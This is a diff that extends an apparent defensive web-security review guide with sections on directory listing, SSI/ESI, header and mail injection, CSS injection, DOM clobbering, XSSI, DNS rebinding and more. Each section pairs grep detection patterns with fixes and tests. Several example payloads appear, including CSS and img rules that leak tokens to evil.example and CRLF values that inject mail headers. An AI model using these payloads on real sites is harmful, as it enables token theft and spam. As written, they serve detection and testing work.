@@ -23,6 +23,24 @@ rg -n 'ECB|Math\.random\(|verify *= *False|rejectUnauthorized: *false|InsecureSk
 rg -n 'except *(Exception)?:\s*(pass|return True)|catch *\([^)]*\) *\{\s*\}|DEBUG *= *True|stack: *err\.stack|res\.(send|json)\(err\)' .   # §16
 rg -n -U -i -e 'catch[^{\n]*\{[^}]{0,200}(allow\w*|ok|valid|authori[sz]ed|safe|pass\w*)["\x27]?\s*[:=]\s*true' -e 'catch[^{\n]*\{\s*\n?\s*(return\s+true|next\(\))' -e 'except[^\n]*:\s*\n[^\n]*\n?[^\n]*return\s+True' .   # §16 a check that answers "allowed" when it throws (fail open), including `catch {` with no binding and bodies on the next line
 rg -n -i '\b(console|logger|log)\.(log|info|debug|warn|error)\(.*(password|secret|token|authorization)' .   # §16
+rg -n -i -e 'autoindex\s+on|Options\s+([^\n#]*\s)?\+?Indexes\b|serve-index|serveIndex\(|UseDirectoryBrowser|directoryBrowse\s+enabled="true"|dir-listing\.activate|<param-name>listings|file_server\s+browse|show_indexes\s*[=:]\s*True|http\.FileServer(FS)?\(' -e 'express\.static\(\s*["\x27]?(\.|/|__dirname|process\.cwd\(\))["\x27]?\s*[,)]' .   # §17 directory listing switched on (Go lists by default), or the project folder itself served
+rg --files --hidden -g '!.git' -g '!**/node_modules/**' . | rg -i '\.(bak|old|orig|save|swp|swo|sql|dump|sqlite3?|har|pem|key|p12|pfx|7z|rar|tgz|zip|map)$|~$|(^|/)(phpinfo|info|adminer|install|test)\.php$|(^|/)\.(env|htpasswd|DS_Store|git-credentials)(\.[a-z]+)?$'   # §17 backups, dumps, keys and leftovers: does any of them reach the published folder or the image?
+rg -n -i -g '*Dockerfile*' '^(COPY|ADD)\s+(--\S+\s+)*\./?\s+\S*(html|www|public|htdocs|webroot)' .   # §17 the whole project copied into the web root
+rg -n -i -e 'sourcemaps?["\x27]?\s*[:=]\s*["\x27]?(true|inline)|productionBrowserSourceMaps|GENERATE_SOURCEMAP|sourceMappingURL|devtool\s*:\s*["\x27][\w-]*source-map' -e 'TraceEnable\s+(on|extended)|allowTrace\s*=\s*"true"' -e '<!--[^>\n]{0,200}(todo|fixme|passw|secret|token|internal|staging|admin)' -g '!*.md' -g '!*lock*' -g '!**/node_modules/**' .   # §17 source maps, TRACE, telling HTML comments
+rg -n -i -e '\bssi\s+on\b|ssi_types|mod_include|XBitHack|Options\s+([^\n#]*\s)?\+?Includes(NOEXEC)?\b|server-parsed|AddOutputFilter\s+INCLUDES|<!--#(include|exec|echo|set|config)|<esi:|do_esi|Surrogate-Control[^\n]*ESI' -g '!*.md' .   # §18 server-side and edge includes
+rg -n -i -e 'target\s*=\s*\{?\s*["\x27]_blank' -e 'window\.open\(' -g '!*.md' . | rg -v -i 'noopener|noreferrer'   # §19 new tab without noopener: is the address foreign or from a user?
+rg -n -i -e 'rel\s*=\s*["\x27]([^"\x27]*\s)?opener\b' .   # §19 the handle given on purpose
+rg -n -i -e '\b(setHeader|set_header|add_header|send_header|addHeader|appendHeader|header|writeHead|Header\(\)\.(Set|Add)|headers\.(set|append|add))\([^\n]*(\$\{|["\x27]\s*[+.]\s*[$\w]|%\s*\(?\w+\)?\s*\)|\.format\(|\bf["\x27][^"\x27\n]*\{)' -e '["\x27](Content-Disposition|Location|Set-Cookie|Link|Content-Type)["\x27]\]?\s*[:,=]\s*(\bf["\x27][^\n]*\{|`[^`\n]*\$\{|["\x27][^"\x27\n]*["\x27]\s*[+%])' .   # §20 header value joined from text: can a user put a line break or a quote in it?
+rg -n -i -e 'smtplib|sendmail|nodemailer|PHPMailer|MimeMessage|SmtpClient|smtp\.SendMail|ActionMailer|imaplib|imap_open|ImapFlow|\bmail\(\s*[$]' -e '["\x27`](Subject|To|Cc|Bcc|From|Reply-To):\s*(\$\{|["\x27]\s*[+.]|%s|\{\w)' -e '(data|event):\s*(\$\{|\{\w|%s)' -g '!*.md' -g '!*lock*' .   # §20 mail and event streams: fields set one by one, or text joined?
+rg -n -i -e '<style[^>]*>[^<\n]*(\{\{|\$\{|<%)' -e 'style\s*=\s*["\x27`][^"\x27`\n]*(\{\{|\$\{|<%)' -e 'cssText\s*=|insertRule\(|custom_?css|theme_?css' -g '!*.md' .   # §21 user text inside CSS
+rg -n -e 'ng-app|\$compile\(|\$interpolate\(|\$parse\(|Vue\.compile\(|\bx-html\b|template:\s*[^\n]*(innerHTML|\$\{|["\x27]\s*\+)' -e 'window\.\w+\s*(\|\||\?\?)\s*[\w{\["\x27]' -e 'SANITIZE_(DOM|NAMED_PROPS)\s*:\s*false' -g '!*.md' -g '!*.min.js' .   # §22 browser templates built from data; globals that HTML can overwrite
+rg -n -i -e 'jsonp|[?&]callback=|(query|args|params|GET)\W{1,4}(callback|jsonp)\b' -g '!*.md' -g '!*lock*' .   # §23 JSONP
+rg -n -i -e '\b(fetch|axios|ky|got|request|(axios|api|http|client|[$]http)\.\w+)(<[^>\n]*>)?\(\s*(`[^`\n]*/\$\{|["\x27][^"\x27\n]*/["\x27]\s*\+)' -g '*.ts' -g '*.tsx' -g '*.js' -g '*.jsx' -g '*.vue' -g '*.svelte' . | rg -v 'encodeURIComponent'   # §24 value placed in the path of the app's own API call: from the page address?
+rg -n -e 'serviceWorker\.register\(|importScripts\(|caches\.(open|match)\(|Service-Worker-Allowed|workbox' -g '!*.md' -g '!*lock*' .   # §25 service workers: which answers are stored, what happens at logout?
+rg -n -i -e 'allowedHosts["\x27]?\s*[:=]\s*(true|\[?\s*["\x27]all)|disableHostCheck|DANGEROUSLY_DISABLE_HOST_CHECK' -e '(listen|bind|serve|host|addr)\w*\W[^\n]{0,60}["\x27](127\.0\.0\.1|localhost)' -g '!*.md' -g '!*test*' .   # §26 local services: is the Host header checked, is there a login?
+rg -n -e '\.normalize\(\s*["\x27]NF|unicodedata\.normalize|Normalizer\.normalize|NormalizationForm|norm\.NFK?[CD]|unicode_normalize|Normalizer::normalize' -e '(?i)(e?mail|user_?name|login)\w*\)?\.?(to_?lower|to_?upper|casefold|downcase|upcase)' -e '(?i)(strtolower|strtoupper|ToLower|ToUpper|lower|upper)\([^)\n]*(mail|user_?name|login)' .   # §27 conversion: before or after the check? same rule as the database?
+rg -n -i -e 'launchdarkly|unleash|flagsmith|growthbook|configcat|openfeature|feature_?(flag|toggle|gate)s?\b|is_?(feature_?)?enabled\(|[?&"\x27]ff_' -g '!*.md' -g '!*lock*' .   # §28 flags: which one guards a login, permission, limit or payment?
+rg -n -e 'WebAssembly\.|wasm-bindgen|wasm-unsafe-eval|wasmtime|wasmer|wasmedge|wazero|EM_ASM|\.wasm\b|WASI' -g '!*.md' -g '!*lock*' .   # §29 WebAssembly
 ```
 
 Labels: A05:2025 Injection incl. XSS (A03:2021); A02:2025 Misconfiguration (A05:2021); A01:2025 for CORS, open redirect and path traversal; A04:2025 Crypto (A02:2021); A06 Insecure Design (races); A08 Integrity (SRI); A09 Logging and Alerting; **A10:2025 Mishandling of Exceptional Conditions** (new). CWE-79, 352 (#3 in 2025), 22, 601, 434, 444, 942, 1021, 362/367, 327/329/330/338, 209, 117, 532, 636, 703/754/755. ASVS `v5.0.0`: V1, V3, V5, V11, V12, V16.
@@ -390,6 +408,149 @@ rg -n -i '\b(console|logger|log)\.(log|info|debug|warn|error)\(.*(password|passw
 rg -n 'console\.log\(req\.(body|headers)|logger\.\w+\(.*request\.(headers|body|data)|morgan\(.combined' .
 ```
 
+## 17. Files and pages the web server should not serve (CWE-548, CWE-530, CWE-538, CWE-540)
+
+**Exploit.** Testers ask for a folder instead of a page, and for names people leave behind. 1) `/uploads/` answers with a list of every file (directory listing). 2) `/index.php.bak`, `/config.old`, `/backup.zip`, `/db.sql`, `/.env` or `/.git/config` is returned as plain text: source code, passwords, customer data. 3) `main.js.map` gives back the readable front-end source with comments. 4) `/phpinfo.php`, sample apps, test pages and installer pages from the framework or server package are still there. 5) `robots.txt`, `sitemap.xml` and HTML comments name the admin area, the staging host or an internal ticket. 6) A search engine has indexed pages that were "only linked internally".
+
+**Indicators.** The listing and file greps in "Grep first". Then read two things greps cannot judge: which folder is the **web root** (nginx `root`, Apache `DocumentRoot`, Express `express.static(...)`, Go `http.FileServer`, the target of the `COPY` line in the Dockerfile) and what ends up in it. Serving the project folder itself (`express.static(".")`, `COPY . /usr/share/nginx/html`) publishes `.git`, configuration and backups. Go's `http.FileServer(http.Dir(...))` lists folders by default; nginx and Express static do not.
+
+**Fix.**
+- Publish a **build output folder** that contains only what visitors need, never the project folder. Keep backups, dumps and exports out of it.
+- Listing off: nginx `autoindex off;` (the default), Apache `Options -Indexes`, Tomcat `listings` = `false`, no `serve-index` or `UseDirectoryBrowser()` on user data, no `browse` in Caddy's `file_server`. Go: serve through a wrapper that answers 404 for folders without an index page.
+- Deny what slips through, as a second layer: dotfiles and backup endings. Keep `/.well-known/` reachable.
+  ```nginx
+  location ^~ /.well-known/ { try_files $uri =404; }
+  location ~ /\. { return 404; }
+  location ~* \.(bak|old|orig|save|swp|sql|dump|map|log)$ { return 404; }
+  ```
+- Source maps: upload them to the error tracker and delete them from the published folder. A published map is not a hole by itself (the JavaScript is public anyway); it becomes a finding when it shows secrets, internal addresses or comments that help an attacker.
+- `robots.txt` hides nothing: it is a public list. Put only harmless paths in it, protect the rest with a login, and use `X-Robots-Tag: noindex` for public pages that should not be found. Strip HTML comments in the build.
+- `TRACE` off (`TraceEnable off` in Apache, no `allowTrace="true"` in Tomcat).
+
+**Test.** Start the production image locally and request a folder without an index page, a dotfile, one backup name and one `.map` file: each answers 404 (or 403), `/.well-known/security.txt` still works if you have it. A build test that lists the published folder and fails on any ending outside an allowlist keeps it that way. Playbook: fix-playbooks-platform.md §26.
+
+## 18. Server-side includes and edge includes (SSI, ESI; CWE-97)
+
+**Exploit.** Some web servers scan the finished page for commands such as `<!--#include virtual="/x" -->` or `<!--#exec cmd="..." -->`. If user text reaches such a page unescaped, or a user can upload a `.shtml` file, the **server** carries out the command: it reads files or runs programs. Caches and CDNs have a similar language (`<esi:include src="..."/>`): injected tags make the edge fetch an internal address or paste another page into the answer.
+
+**Indicators.** The SSI line in "Grep first": nginx `ssi on`, Apache `Options +Includes`, `AddOutputFilter INCLUDES`, `XBitHack on`, `.shtml` files, ESI switched on in Varnish (`do_esi`) or at the CDN. Without one of these there is no finding. With one, trace which pages contain user text.
+
+**Fix.** Switch the feature off; templates do this job. If it must stay: only for a folder that users cannot write to, Apache `Options +IncludesNOEXEC` instead of `+Includes`, user text HTML-escaped before it enters the page (an escaped `&lt;!--#` is harmless), `.shtml` refused at upload (§10), ESI processed only for answers where the application asked for it with a header, and only towards fixed hosts. **Test:** save the text `<!--#echo var="DATE_LOCAL" -->` in a field and open the page: the text is shown as typed, no date appears. Playbooks: fix-playbooks-code.md §7 (text treated as a template) and §8.
+
+## 19. Links that open a new tab: reverse tabnabbing (CWE-1022)
+
+**Exploit.** A page you link to in a new tab can get a handle on your tab (`window.opener`) and send it to another address. The user returns to what looks like your site, sees a login form, and types the password into a copy.
+
+**What is still true.** Current browsers treat `target="_blank"` on links as `noopener` by default, so a plain link is low severity (older browsers and embedded web views). These are still open today: `window.open(url)` without `noopener`, a **named** target (`target="help"`), and `rel="opener"`.
+
+**Indicators.** The `_blank` and `window.open` lines in "Grep first". It matters when the address comes from users or leads to another site. Check the helper that turns addresses in text into links.
+
+**Fix.** `rel="noopener noreferrer"` on every link that leaves the site, set once in the link component or sanitizer; `window.open(url, "_blank", "noopener")` (the call then returns `null`, so code that needs the handle for your own pop-up keeps it only for your own origin); `Cross-Origin-Opener-Policy: same-origin` (or `same-origin-allow-popups` when a sign-in or payment pop-up needs the handle) as a second layer. **Test:** render a user link and assert the `rel` value; in the browser, open it and check that `window.opener` is `null` in the new tab. Playbook: fix-playbooks-code.md §79.
+
+## 20. Line breaks in headers, mail and event streams (CWE-93, CWE-113, CWE-88)
+
+Headers, mail and Server-Sent Events are text formats where a line break starts the next field. User text with a line break (`\r\n`, in a URL `%0d%0a`) therefore adds fields of its own.
+
+**Exploits.**
+- **HTTP answers (response splitting).** A file name, redirect target, language or tracking value is copied into a header: `Content-Disposition: attachment; filename="<user text>"`. The line break adds `Set-Cookie` (session fixation) or ends the headers and starts a page of the attacker's (XSS, poisoned cache). Current Node, Go, Java servers, PHP `header()` and Python `http.client` refuse or strip line breaks in most places; hand-written servers, old runtimes, proxies and header strings joined by hand do not.
+- **Mail headers.** A contact form puts the visitor's address or subject into the mail. `a@b.example\r\nBcc: list...` turns the form into a spam sender under your name; with a second empty line the attacker also writes the body. Extra recipients in one field (`a@x.example,b@y.example`) need no line break at all.
+- **SMTP and IMAP commands.** Code that talks to a mail server directly, or a webmail that passes a folder name to IMAP, lets a line break add a whole command.
+- **sendmail arguments.** The sender address passed as an extra parameter (`mail(..., "-f" . $from)`) becomes program options (lang-php.md sink table).
+- **Event streams (SSE).** `data: ${text}\n\n` with a line break in `text` ends the event and starts another one with the attacker's `event:` name.
+
+**Indicators.** The header and mail lines in "Grep first". For each: is the value from a user (file name, name, subject, address), and is a library building the message or is text joined?
+
+**Fix.** Let a library build the message and give it **separate values**, never a finished header string (Python `email.message.EmailMessage`, Nodemailer fields, Jakarta Mail `setSubject`, Symfony Mailer, Rails Action Mailer). Refuse values that contain `\r`, `\n` or `\0`; do not just remove them. The sender is a fixed address of yours and the visitor's address goes into `Reply-To`, checked as exactly one address. File names: `filename*=UTF-8''` plus the percent-encoded name, or the framework's download helper. SSE: send JSON (`JSON.stringify` escapes line breaks) or write one `data:` line per line of text.
+```python
+from email.message import EmailMessage
+def contact_mail(visitor: str, subject: str, text: str) -> EmailMessage:
+    if any(c in v for v in (visitor, subject) for c in "\r\n\0") or "," in visitor or ";" in visitor:
+        raise ValueError("bad address or subject")
+    m = EmailMessage()                       # also refuses line breaks itself
+    m["From"], m["To"], m["Reply-To"], m["Subject"] = "web@example.com", "support@example.com", visitor, subject
+    m.set_content(text)
+    return m
+```
+**Test.** Subject, address and file name with `\r\nBcc: x@example.com` or `\r\nX-Test: 1` → 400, or one mail with one recipient and no new header. Against a running copy use a mail catcher on your own machine, never a real mail server. Playbook: fix-playbooks-code.md §76.
+
+## 21. Markup and style injection when scripts are blocked (CWE-79, CWE-80, CWE-74, CWE-610)
+
+A strict CSP stops injected scripts, not injected HTML or CSS. Testers then try this:
+- **HTML only.** A `<form action="https://evil.example">` around your own fields, a fake login box, `<meta http-equiv="refresh">`, `<base href>`, or an unclosed `<img src="https://evil.example/?` that swallows the following text (tokens included) into its address.
+- **CSS injection.** User text inside a `<style>` block, a `style` attribute or a "custom theme" field: cover the page with a fake message, hide a warning, or read attribute values one character at a time with rules like `input[value^="a"] { background: url(https://evil.example/a) }`. That can leak a CSRF token.
+- **Resource manipulation.** The address of a script, frame, style sheet, image or `fetch` is taken from the URL (`iframe.src = params.get("page")`): the page loads the attacker's content, or runs it when it is a script.
+
+**Indicators.** The style line in "Grep first"; `.src`, `.href`, `.action` and `import(` set from the URL or stored text (sinks in §1).
+
+**Fix.** Escape HTML as in §1. Sanitizers: forbid `style`, `form`, `input`, `base`, `meta` and `link` for user content (`DOMPurify.sanitize(x, { FORBID_TAGS: ["style", "form"], FORBID_ATTR: ["style"] })`). Themes: accept a checked colour (`^#[0-9a-fA-F]{6}$`) or a name from a list, never free CSS. Resource addresses: a name looked up in your own list. CSP additions that help here: `form-action 'self'`, `base-uri 'none'`, `style-src` and `img-src` limited to known hosts. **Test:** a `<form>` and a `style` attribute in stored text are gone after rendering; a theme colour `red;} input{...` → 400; `?page=//evil.example` loads nothing foreign. Playbook: fix-playbooks-code.md §8.
+
+## 22. Client-side template injection and DOM clobbering (CWE-1336, CWE-79)
+
+**Client-side template injection.** The server prints user text into a page that Angular, AngularJS, Vue or Alpine then reads as a **template**: `{{ ... }}` in a display name is executed in the browser, although the server escaped `<` and `>` correctly. Typical cause: a server-rendered page with `ng-app` or `createApp(...).mount("#app")` around content that contains user text, or a `template:` string built from data. AngularJS has had no security fixes since January 2022: its presence is a finding of its own. **Fix:** mount the framework only on parts without server-rendered user text; hand data over as JSON or props; `v-pre` (Vue) or `ng-non-bindable` (Angular) around user text; never compile templates from data. **Test:** the text `{{7*7}}` is shown as typed, not as `49`.
+
+**DOM clobbering.** Allowed, harmless-looking HTML overwrites JavaScript variables: the browser makes elements with an `id` or `name` available as properties of `window` and `document`. `<a id="config" href="https://evil.example/x.js">` turns `window.config || {}` into the attacker's value, and the script loads from there. **Fix:** do not read settings from undeclared globals (`const` inside a module; check the type before use); sanitizer option `SANITIZE_NAMED_PROPS: true` (DOMPurify) or strip `id` and `name` from user HTML. **Test:** sanitize `<a id="config"></a><form name="body"></form>` and assert that no plain `id="config"` or `name="body"` remains. Playbooks: fix-playbooks-code.md §7, §8.
+
+## 23. Data other sites can observe: script inclusion and cross-site leaks (CWE-200, CWE-203, CWE-942)
+
+**Cross-site script inclusion (XSSI).** A `<script src="https://your-site/...">` on any other site loads your answer **with the visitor's cookies** where cookies are sent cross-site. If that answer is JavaScript with personal data (JSONP, a generated `user.js`, a service returning `callback({...})`), the other site reads it.
+
+**Cross-site leaks (XS-Leaks).** The other site cannot read your page but can observe side effects: did the image load or fail, how many frames does the window contain, how long did it take, did a download start? From "`/search?q=...` gives results or not" it learns private facts about the logged-in visitor.
+
+**Indicators.** The JSONP line in "Grep first"; scripts generated per user; search, "is this mine" and file addresses that answer differently (200 or 404, redirect or not, number of frames) depending on the user's data and that can be opened with GET.
+
+**Fix.** No personal data in JavaScript files; remove JSONP and use CORS with an exact list (§4). JSON with `Content-Type: application/json` and `nosniff`. Session cookie `SameSite=Lax` or `Strict`. Then one shared rule on the server for everything behind the login: refuse requests with `Sec-Fetch-Site: cross-site` unless they are a normal page navigation (`Sec-Fetch-Mode: navigate`, GET, not into a frame). `Cross-Origin-Resource-Policy: same-origin`, `Cross-Origin-Opener-Policy: same-origin`, `frame-ancestors` (§5, §6). Sensitive search uses POST. **Test:** a personal JSON or script address requested with `Sec-Fetch-Site: cross-site` and `Sec-Fetch-Mode: no-cors` → 403; `?callback=x` changes nothing. Playbook: fix-playbooks-code.md §79.
+
+## 24. Client-side path traversal (CWE-22, CWE-352)
+
+**Exploit.** The front end puts a value from the page address into the path of its own API call: `` fetch(`/api/items/${id}`) ``. A link with `id` = `../users/me/delete?x=` makes the victim's own app call another address, with the victim's login **and** the anti-CSRF token. Testers call it "CSRF without a cross-site request". With GET it can load attacker-controlled JSON, for example an uploaded file, and lead to XSS.
+
+**Indicators.** The `fetch` line in "Grep first", restricted to values that come from the URL, from router parameters (they arrive decoded: `%2F` becomes `/`) or from stored data.
+
+**Fix.** Check the format first (`/^[0-9]+$/`, a UUID), then `encodeURIComponent(id)`, in **one** API client that takes a path pattern and values separately. `encodeURIComponent` alone leaves `..` as it is, so reject `.` and `..`. Server: no state change on GET, 404 for unexpected paths. **Test:** call the client with `../users/me`, `..`, `%2e%2e%2fusers` → no request is sent. Playbook: fix-playbooks-code.md §79.
+
+## 25. Service workers and offline copies (CWE-524, CWE-829)
+
+**What can go wrong.** A service worker is a script that sits between your pages and the network and keeps running after the tab is closed. 1) Its address or the scripts it loads (`importScripts(...)`) come from a parameter or from a folder with uploads: one XSS or upload becomes permanent control over all pages below it. 2) It stores **personal** API answers in Cache Storage: the next user of the device sees them after logout. 3) A faulty version keeps serving old, vulnerable pages after you shipped the fix.
+
+**Indicators.** The service-worker line in "Grep first". Read the `fetch` handler: what does it store, and is anything behind a login among it? `Service-Worker-Allowed: /` widens its reach.
+
+**Fix.** A fixed, same-origin worker address outside every upload folder; no parameters in it; `importScripts` only with your own files. Store only public build files; never store answers with `Cache-Control: no-store` or from `/api/`. On logout delete the caches (`caches.keys()` then `caches.delete`) and send `Clear-Site-Data: "cache", "storage"`. Serve the worker file with `Cache-Control: no-cache` and keep a tested "unregister" version ready. CSP `worker-src 'self'`. **Test:** log in, open a personal page, log out, go offline, open the address again: no personal data.
+
+## 26. Local and internal services reachable through the browser: DNS rebinding (CWE-350, CWE-346)
+
+**Exploit.** A service listens on `localhost` or in the office network and has no login, "because only we can reach it": a developer tool, a desktop helper, a router page, a local AI or MCP server. The victim opens the attacker's page. The attacker's domain first points to their own server and seconds later to `127.0.0.1`. For the browser it is still the same site, so the page can read the local service. (For requests that **your server** makes, see access-control-and-apis.md §8.)
+
+**Indicators.** The listen and host-check lines in "Grep first": a service bound to `127.0.0.1` or `0.0.0.0` without a check of `Host`; dev servers with the host check switched off (`allowedHosts: true`, `disableHostCheck: true`).
+
+**Fix.** Compare `Host` with a fixed list (`localhost:PORT`, `127.0.0.1:PORT`) and refuse everything else with 403; check `Origin` for requests that carry one; require a token or login even on localhost; use HTTPS for internal services (the certificate does not fit the attacker's name). Keep the dev server's host check on. **Test:** `curl -H "Host: evil.example" http://127.0.0.1:PORT/` → 403. Playbook: fix-playbooks-code.md §35.
+
+## 27. Unicode and upper/lower case (CWE-176, CWE-178, CWE-180)
+
+**Exploit.** Different characters become the same one after a conversion. 1) Filter first, convert later: full-width `＜script＞` or `．．／` passes the check, and NFKC turns it into `<script>` or `../`. 2) Account mix-up: a reset for `ADMIN@EXAMPLE.COM` written with a special letter (`ı` without a dot becomes `I` in upper case; `K`, the Kelvin sign, becomes `k` in lower case) matches the victim's row, and the mail goes to the address **as typed**. 3) Two user names that look or compare the same in the database (its collation ignores case or accents) but not in the code. 4) One character becomes many (`ﷺ` becomes 18), so a length check before the conversion is wrong.
+
+**Indicators.** The normalisation and case lines in "Grep first". Compare the order: convert → check → use is right, check → convert → use is the bug. Does the database compare with the same rules as the code?
+
+**Fix.** At the entry: check that the text is valid Unicode, convert **once** (NFC for text, NFKC plus case folding for login names), then check, then use and store exactly that value. A unique index on the converted form. Send reset and verification mail only to the address **stored in the database**. Limit login names to a plain character set where the product allows it. **Test:** full-width `../`, a Kelvin sign in a user name and an upper-case address with a dotless `ı` → rejected, or no mail to an address that is not stored. Playbook: fix-playbooks-code.md §58 (two parts read the same input differently), §20 for reset mails.
+
+## 28. Feature flags that switch security (CWE-602, CWE-636, CWE-489)
+
+**Exploit.** 1) The browser receives the flags (`{"mfaRequired": false, "adminPanel": false}`), the user changes them there, and the server never checks again. 2) A header, cookie or parameter (`?ff_new_checkout=1`) overrides a flag in production. 3) The flag service is down and the default is "check off". 4) An old code path behind a flag nobody removed has not received the last fixes. 5) The flag list sent to every browser names unreleased features and customers.
+
+**Indicators.** The flag line in "Grep first". For each flag that guards a login step, a permission, a limit or a payment: where is it evaluated, who may override it, which default applies on an error?
+
+**Fix.** Flags decide what is **shown**; permission checks on the server decide what is **allowed** and run with the flag on or off. Evaluate security flags on the server only, default to the stricter value on an error or timeout, no override from requests in production, changes logged and limited to few people, every flag with an owner and an end date. Send the browser only the flags the current page needs. **Test:** for both flag states and for "flag service unreachable": the protected address without permission → 403. Playbooks: fix-playbooks-code.md §14, §17.
+
+## 29. WebAssembly (CWE-602, CWE-119, CWE-284, CWE-400)
+
+A `.wasm` file in the browser is public code, like JavaScript: anyone can read, change and call it. Check these points; leave out what does not exist in the repo.
+- **Secrets and decisions inside the module.** Keys, internal addresses, licence, price or permission checks: move them to the server (`strings module.wasm` shows constants; debug names and source maps are stripped for release).
+- **Memory errors.** C, C++ and unsafe Rust keep their bugs inside WebAssembly: an overflow cannot leave the module's memory, but it can change other values there, which then reach the page. Fix in the source (lang-rust-c-cpp.md, fix-playbooks-code.md §38). Treat everything that comes out of the module as untrusted before it enters HTML (§1), `eval`-like glue such as `EM_ASM`, or objects (§14a).
+- **Rights of modules on the server** (Wasmtime, Wasmer, WasmEdge, wazero, edge functions, plug-ins): each module gets only the imports it needs; no `/` as a mounted folder, read-only where possible, no full environment, no open network (SSRF, access-control-and-apis.md §8). A fresh instance per tenant or request.
+- **Limits.** Maximum memory, a time or fuel limit per call, a size limit for modules that users upload, and compilation in a separate process.
+- **Page settings.** CSP `'wasm-unsafe-eval'` instead of `'unsafe-eval'`. `Cross-Origin-Embedder-Policy` only when threads need it.
+
+**Test.** Unit tests for exported functions with empty, maximum-length and over-long input under a sanitizer build; a server-side module that loops or asks for too much memory is stopped by the limit; reading a file outside its folder fails.
+
 ---
 
 ## Checklist
@@ -416,3 +577,9 @@ rg -n 'console\.log\(req\.(body|headers)|logger\.\w+\(.*request\.(headers|body|d
 - [ ] Crypto: AEAD with unique nonces, CSPRNG for tokens, constant-time compares, TLS verification on, TLS 1.2+
 - [ ] Security decisions fail closed; no empty catch around auth; transactions roll back; generic errors with a correlation ID; debug off
 - [ ] Security events logged; no secrets or PII in logs; CR/LF neutralized or structured logging
+- [ ] Published folder holds build output only: no listing, backups, dumps, dotfiles, sample pages or telling comments; source maps not published; `TRACE` off
+- [ ] SSI and ESI off, or out of reach of user text and uploads
+- [ ] New-tab links and `window.open` use `noopener`; no header, mail field or event-stream line is joined from user text
+- [ ] User HTML cannot bring `style`, `form`, `base`, or plain `id`/`name`; no browser template is built from data; no JSONP or personal data in scripts
+- [ ] Values in API paths checked and encoded in the front end; service worker stores no personal answers; local services check `Host`
+- [ ] Unicode converted once, before the check; mails go to the stored address; security flags checked on the server and strict on failure; WebAssembly modules hold no secrets and run with limits
